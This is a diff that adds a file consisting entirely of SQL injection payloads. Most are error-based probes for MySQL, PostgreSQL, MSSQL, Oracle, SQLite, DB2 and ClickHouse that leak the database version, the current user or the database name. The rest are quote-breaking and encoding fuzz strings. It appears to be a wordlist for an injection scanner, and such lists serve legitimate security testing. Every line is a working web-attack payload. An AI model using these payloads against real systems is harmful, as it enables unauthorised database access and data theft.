@@ -1,0 +1,69 @@
+'
+"
+`
+')
+")
+\
+'"`
+%27
+%22
+' AND extractvalue(1,concat(0x7e,version()))-- -
+' AND extractvalue(1,concat(0x7e,(SELECT user())))-- -
+' AND updatexml(1,concat(0x7e,version()),1)-- -
+' AND updatexml(1,concat(0x7e,(SELECT database())),1)-- -
+" AND extractvalue(1,concat(0x7e,version()))-- -
+1 AND extractvalue(1,concat(0x7e,version()))
+1 AND updatexml(1,concat(0x7e,version()),1)
+' AND (SELECT 1 FROM (SELECT COUNT(*),concat(version(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -
+' AND exp(~(SELECT * FROM (SELECT version())a))-- -
+' AND GTID_SUBSET(concat(0x7e,version()),1)-- -
+' AND JSON_KEYS((SELECT CONVERT((SELECT concat(0x7e,version())) USING utf8)))-- -
+' AND ST_LatFromGeoHash(version())-- -
+' AND polygon((SELECT * FROM (SELECT * FROM (SELECT version())a)b))-- -
+' AND NAME_CONST(version(),1)-- -
+' AND 1=CAST(version() AS int)-- -
+' AND 1=CAST((SELECT current_user) AS int)-- -
+1 AND 1=CAST(version() AS int)
+' AND 1=version()::int-- -
+'||CAST(version() AS int)||'
+' AND 1=CAST(chr(126)||version()||chr(126) AS numeric)-- -
+' AND query_to_xml('select version()',true,true,'')::text::int=1-- -
+' AND 1=CONVERT(int,@@version)-- -
+' AND 1=CONVERT(int,(SELECT user_name()))-- -
+' AND 1=CONVERT(int,db_name())-- -
+1 AND 1=CONVERT(int,@@version)
+' AND 1=@@version-- -
+' AND 1=CAST(@@version AS int)-- -
+' AND 1=(SELECT TOP 1 name FROM sysobjects)-- -
+'+CONVERT(int,@@version)+'
+' HAVING 1=1-- -
+' GROUP BY 1 HAVING 1=1-- -
+' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT banner FROM v$version WHERE ROWNUM=1))-- -
+' AND 1=utl_inaddr.get_host_name((SELECT user FROM DUAL))-- -
+' AND 1=XMLType((SELECT '<:'||user||'>' FROM DUAL))-- -
+' AND 1=dbms_utility.sqlid_to_sqlhash((SELECT banner FROM v$version WHERE ROWNUM=1))-- -
+' AND 1=TO_NUMBER((SELECT banner FROM v$version WHERE ROWNUM=1))-- -
+'||TO_CHAR(1/0)||'
+' AND (SELECT CASE WHEN 1=1 THEN TO_CHAR(1/0) ELSE 'a' END FROM DUAL)='a'-- -
+' AND (SELECT CASE WHEN 1=2 THEN TO_CHAR(1/0) ELSE 'a' END FROM DUAL)='a'-- -
+' AND (SELECT CASE WHEN 1=1 THEN 1/0 ELSE 1 END)=1-- -
+' AND (SELECT CASE WHEN 1=2 THEN 1/0 ELSE 1 END)=1-- -
+' AND 1=(SELECT CASE WHEN 1=1 THEN 1/(SELECT 0) ELSE 1 END)-- -
+' AND 1=(SELECT CASE WHEN 1=1 THEN load_extension(1) ELSE 1 END)-- -
+' AND abs(-9223372036854775808)-- -
+' AND 1=CAST((SELECT sqlite_version()) AS int)-- -
+' AND 1=RAISE_ERROR('70001',(SELECT current server FROM SYSIBM.SYSDUMMY1))-- -
+' AND 1=throwIf(1,version())-- -
+' AND 1=(SELECT 1 UNION SELECT 2)-- -
+' AND 1=(SELECT NULL FROM nonexistent_table_zxq)-- -
+' AND nonexistent_function_zxq()-- -
+' ORDER BY 9999-- -
+' UNION SELECT 1-- -
+1'"
+1'"\
+1\'
+'||'
+'-0-'
+' AND 'a'='a'))
+%bf%27
+%c0%af'
